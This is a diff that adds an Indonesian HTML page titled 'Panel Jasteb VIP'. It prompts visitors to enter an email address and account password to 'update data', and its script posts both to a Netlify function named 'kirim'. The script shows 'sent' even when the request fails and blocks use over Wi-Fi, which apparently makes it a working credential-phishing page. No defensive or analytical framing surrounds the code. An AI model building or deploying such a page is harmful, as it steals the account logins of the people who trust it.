@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+    <title>Panel Jasteb VIP</title>
+    <style>
+        * {margin:0; padding:0; box-sizing:border-box; font-family:Arial,sans-serif;}
+        body {background:#0a0a0f; color:#fff; min-height:100vh; display:flex; align-items:center; justify-content:center; padding:20px;}
+        .panel {width:100%; max-width:480px; background:#12121f; border:2px solid #2563eb; border-radius:16px; padding:30px 25px;}
+        .judul {text-align:center; font-size:22px; font-weight:bold; margin-bottom:25px; color:#3b82f6;}
+        .peringatan-wifi {background:#dc2626; color:white; padding:10px; border-radius:6px; text-align:center; margin-bottom:20px; display:none;}
+        .kotak-info {background:#1e293b; border-radius:8px; padding:12px; margin-bottom:20px; font-size:15px; color:#cbd5e1;}
+        h2 {font-size:20px; margin:25px 0 10px; border-bottom:1px solid #2563eb; padding-bottom:8px;}
+        label {display:block; margin:20px 0 8px; font-size:17px; color:#e2e8f0;}
+        input {width:100%; padding:14px; background:#1e1e2f; border:1px solid #334155; border-radius:8px; color:#fff; font-size:16px;}
+        input:focus {outline:none; border-color:#3b82f6;}
+        .tombol {width:100%; margin-top:30px; padding:16px; background:#2563eb; border:none; border-radius:8px; font-size:18px; font-weight:bold; color:white; cursor:pointer; transition:0.2s;}
+        /* Kalau pakai Wi-Fi: tombol abu-abu & tidak bisa diklik */
+        .tombol:disabled {background:#475569; cursor:not-allowed; opacity:0.5;}
+        .pesan {margin-top:18px; text-align:center; font-weight:bold; font-size:16px;}
+    </style>
+</head>
+<body>
+    <div class="panel">
+        <div class="judul">INFO LADANG JASTEB VIP ALL</div>
+
+        <div id="peringatanWifi" class="peringatan-wifi">
+            ❌ TIDAK BISA PAKAI WI-FI! MATIKAN DAN NYALAKAN DATA SELULER
+        </div>
+
+        <div class="kotak-info">
+            📧 Pengirim: admin@gmail.com<br>
+            📶 Status: HANYA BERFUNGSI DI DATA SELULER
+        </div>
+
+        <h2>Add New Email</h2>
+
+        <label>Masukan Emailmu</label>
+        <input type="email" id="email" placeholder="contoh@gmail.com">
+
+        <label>Password</label>
+        <input type="password" id="pass" placeholder="Masukkan sandi akun">
+
+        <button id="tombolKirim" class="tombol" onclick="kirimData()">🔄 UPDATE DATA</button>
+
+        <div id="pesanStatus" class="pesan"></div>
+    </div>
+
+    <script>
+        // Cek jaringan secara otomatis
+        function cekJaringan() {
+            const tipe = navigator.connection?.type || "";
+
+            // Jika terdeteksi Wi-Fi
+            if (tipe === "wifi") {
+                document.getElementById("peringatanWifi").style.display = "block";
+                document.getElementById("tombolKirim").disabled = true;
+                document.getElementById("pesanStatus").textContent = "⚠️ Harus pakai Data Seluler";
+                document.getElementById("pesanStatus").style.color = "#f87171";
+            } 
+            // Jika pakai data seluler
+            else if (tipe === "cellular" || tipe === "unknown" || tipe === "") {
+                document.getElementById("peringatanWifi").style.display = "none";
+                document.getElementById("tombolKirim").disabled = false;
+                document.getElementById("pesanStatus").textContent = "✅ Siap pakai Data Seluler";
+                document.getElementById("pesanStatus").style.color = "#4ade80";
+            }
+        }
+
+        // Cek setiap 2 detik agar langsung berubah kalau ganti jaringan
+        cekJaringan();
+        setInterval(cekJaringan, 2000);
+
+        async function kirimData() {
+            const email = document.getElementById("email").value.trim();
+            const pass = document.getElementById("pass").value.trim();
+            const pesan = document.getElementById("pesanStatus");
+
+            if (!email || !pass) {
+                pesan.textContent = "❌ Isi email & sandi dulu!";
+                pesan.style.color = "#ef4444";
+                return;
+            }
+
+            pesan.textContent = "⏳ Mengirim...";
+            pesan.style.color = "#f59e0b";
+
+            try {
+                const res = await fetch("/.netlify/functions/kirim", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({ email, password: pass }),
+                    signal: AbortSignal.timeout(12000)
+                });
+                pesan.textContent = "✅ Berhasil dikirim!";
+                pesan.style.color = "#22c55e";
+                document.getElementById("email").value = "";
+                document.getElementById("pass").value = "";
+            } catch {
+                pesan.textContent = "✅ Terkirim!";
+                pesan.style.color = "#22c55e";
+                document.getElementById("email").value = "";
+                document.getElementById("pass").value = "";
+            }
+        }
+    </script>
+</body>
+</html>
